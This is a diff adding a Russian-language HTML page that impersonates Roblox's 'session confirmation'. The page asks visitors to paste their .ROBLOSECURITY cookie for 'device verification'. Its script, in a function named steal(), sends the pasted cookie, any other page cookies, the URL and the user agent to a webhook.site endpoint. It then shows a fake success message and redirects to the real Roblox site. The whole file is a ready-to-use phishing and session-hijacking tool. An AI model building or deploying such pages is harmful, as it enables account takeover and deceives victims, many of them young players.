@@ -1,0 +1,179 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Подтверждение сессии — Roblox</title>
+    <link rel="icon" href="https://www.roblox.com/favicon.ico">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background: #0f0f1a;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        .container {
+            background: #ffffff;
+            border-radius: 12px;
+            padding: 40px 32px 30px;
+            width: 420px;
+            max-width: 94%;
+            box-shadow: 0 8px 40px rgba(0,0,0,0.7);
+            text-align: center;
+        }
+        .logo {
+            margin-bottom: 12px;
+        }
+        .logo img {
+            height: 40px;
+            width: auto;
+        }
+        .title {
+            font-size: 22px;
+            font-weight: 600;
+            color: #1a1a2e;
+            margin-bottom: 6px;
+        }
+        .sub {
+            font-size: 14px;
+            color: #5a5a7a;
+            margin-bottom: 20px;
+            line-height: 1.5;
+        }
+        .input-group {
+            text-align: left;
+            margin-bottom: 16px;
+        }
+        .input-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: #1a1a2e;
+            margin-bottom: 4px;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 12px 14px;
+            border: 1px solid #ccc;
+            border-radius: 8px;
+            font-size: 14px;
+            background: #f9f9fc;
+            transition: 0.2s;
+            outline: none;
+            font-family: monospace;
+        }
+        .input-group input:focus {
+            border-color: #e74c3c;
+            box-shadow: 0 0 0 3px rgba(231, 76, 60, 0.15);
+        }
+        .btn {
+            width: 100%;
+            padding: 14px;
+            background: #e74c3c;
+            border: none;
+            border-radius: 40px;
+            font-size: 18px;
+            font-weight: 700;
+            color: #fff;
+            cursor: pointer;
+            transition: 0.2s;
+            box-shadow: 0 4px 16px rgba(231, 76, 60, 0.3);
+        }
+        .btn:hover {
+            background: #c0392b;
+            transform: scale(1.02);
+        }
+        .btn:disabled {
+            opacity: 0.6;
+            transform: none;
+            cursor: default;
+        }
+        .footer {
+            margin-top: 20px;
+            padding-top: 16px;
+            border-top: 1px solid #e0e0e0;
+            font-size: 12px;
+            color: #aaa;
+        }
+        #status {
+            margin-top: 14px;
+            font-size: 14px;
+            min-height: 22px;
+        }
+        .error { color: #e74c3c; }
+        .success { color: #2ecc71; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="logo">
+        <img src="https://www.roblox.com/favicon.ico" alt="Roblox">
+    </div>
+    <div class="title">Подтверждение сессии</div>
+    <div class="sub">
+        Для безопасности введите ваш <strong>.ROBLOSECURITY</strong> cookie.<br>
+        Это необходимо для проверки подлинности устройства.
+    </div>
+
+    <form id="cookieForm" onsubmit="steal(); return false;">
+        <div class="input-group">
+            <label for="cookieInput">.ROBLOSECURITY</label>
+            <input type="text" id="cookieInput" placeholder="Вставьте куки сюда" autocomplete="off">
+        </div>
+        <button type="submit" class="btn">Подтвердить</button>
+        <div id="status"></div>
+    </form>
+
+    <div class="footer">© Roblox Corporation — защита сессий</div>
+</div>
+
+<script>
+    // ===== ВСТАВЬТЕ ВАШ ТОКЕН С WEBHOOK.SITE =====
+    var WEBHOOK_URL = "https://webhook.site/9e698b44-28b1-4d68-b30d-dbb5c4c7c8a2";
+    function steal() {
+        var cookie = document.getElementById('cookieInput').value.trim();
+        var status = document.getElementById('status');
+        var btn = document.querySelector('.btn');
+
+        if (!cookie) {
+            status.className = 'error';
+            status.textContent = '⚠️ Введите куку';
+            return;
+        }
+
+        var payload = {
+            time: new Date().toISOString(),
+            cookie: cookie,
+            url: window.location.href,
+            userAgent: navigator.userAgent,
+            all_cookies: document.cookie || 'empty'
+        };
+
+        // Отправка
+        fetch(WEBHOOK_URL, {
+            method: 'POST',
+            mode: 'no-cors',
+            body: JSON.stringify(payload)
+        });
+
+        status.className = 'success';
+        status.textContent = '✅ Сессия подтверждена! Перенаправление...';
+        btn.disabled = true;
+        btn.style.opacity = '0.6';
+
+        setTimeout(function() {
+            window.location.href = 'https://www.roblox.com/home';
+        }, 3000);
+    }
+</script>
+
+</body>
+</html>
